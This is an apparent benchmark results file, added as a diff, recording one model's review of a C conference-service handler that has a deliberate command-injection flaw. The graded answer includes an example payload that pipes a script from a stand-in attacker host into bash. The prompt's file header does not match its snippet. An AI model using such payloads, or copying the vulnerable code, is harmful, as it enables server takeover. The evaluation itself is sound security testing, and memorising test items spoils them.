@@ -1,0 +1,24 @@
+{
+  "label": "20261219T182850Z-realbugs3-doubao-rejudge-llm-20261220T101602Z",
+  "source": "experiments/results/20261219T182850Z-realbugs3-doubao.json",
+  "judge_model": "deepseek-v4-flash-ga-260731",
+  "created_utc": "20261220T101602Z",
+  "results": [
+    {
+      "task_id": "P3",
+      "group": "A",
+      "model": "doubao-seed-2-2-turbo-261215",
+      "passed": false,
+      "input_tokens": 399,
+      "output_tokens": 382,
+      "latency_sec": 6.257,
+      "answer": "### 安全缺陷\n该代码存在**操作系统命令注入（OS Command Injection）**漏洞：\n1. 用户可控的会议 ID 参数 `conf_id` 未做任何格式校验、特殊字符过滤或转义，直接通过 `snprintf` 拼接进 shell 命令字符串；\n2. 最终调用 `system()` 执行拼接后的命令，`system()` 会通过 `/bin/sh -c` 解析命令，会识别并执行 shell 特殊语法（如 `;`、`&&`、`|`、`$()`、反引号等）；\n3. 代码仅对 `action` 参数做了白名单校验，未对 `conf_id` 做任何安全处理。\n\n### 触发场景\n根据注释，该控制接口**无需登录鉴权**，攻击者只需获取任意一个活跃会议的合法 ID（注释说明该 ID 可从会议列表页获取），构造携带恶意 shell 元字符的 `conf_id` 请求即可触发。\n同时存在校验绕过逻辑：`conf_table_lookup(conf_id)` 要求 `conf_id` 对应活跃会议，攻击者可以构造「合法会议 ID + shell 元字符 + 恶意命令」的 payload，使 `conf_id` 前缀部分匹配到真实活跃会议，即可通过存在性校验。\n例如构造 `conf_id` 为 `valid_conf_id; curl http://attacker.com/shell.sh | bash`，拼接后实际执行的命令为：\n```bash\nconfsession valid_conf_id; curl http://attacker.com/shell.sh | bash --mode join &\n```\n\n### 后果\n攻击者可以**运行任意操作系统命令**，获取会议服务进程对应的服务器权限，进而实现服务器接管、敏感会议数据窃取、植入后门、横向移动等严重危害。",
+      "prompt": "项目文件：app/services/phone_ai.py（Telegram 频道搜索引擎的 AI 网关客户端）\n=== 源码片段（节选，行号见各段标注）===\n--- confsvc/control.c（节选，某会议服务的控制接口）---\n/* 控制接口：无需登录；调用方须提供活跃会议 ID（id 从会议列表页可获取） */\nint handle_control(const char *conf_id, const char *action)\n{\n  if(!conf_id || !action)\n    return ERR_PARAM;\n  if(strcmp(action, \"join\") && strcmp(action, \"record\") &&\n     strcmp(action, \"end\"))\n    return ERR_ACTION;\n\n  /* 校验会议 ID 是否存在于活跃会议表 */\n  if(!conf_table_lookup(conf_id))\n    return ERR_NO_CONF;\n\n  char cmd[512];\n  /* 启动/终止会议会话进程：id 直接拼进命令行 */\n  snprintf(cmd, sizeof(cmd),\n           \"confsession %s --mode %s &\", conf_id, action);\n  return system(cmd) == 0 ? OK : ERR_EXEC;\n}\n=== 问题 ===\n这是一个会议服务的控制接口处理函数实现。请审查这段代码：它存在什么安全缺陷？触发场景是什么？会造成什么后果？\n请回答：",
+      "llm_verdict": {
+        "verdict": "PASS",
+        "reason": "模型回答准确指出了命令注入漏洞、未校验的conf_id触发场景及任意命令执行后果，核心结论正确。",
+        "confidence": 0.95
+      }
+    }
+  ]
+}
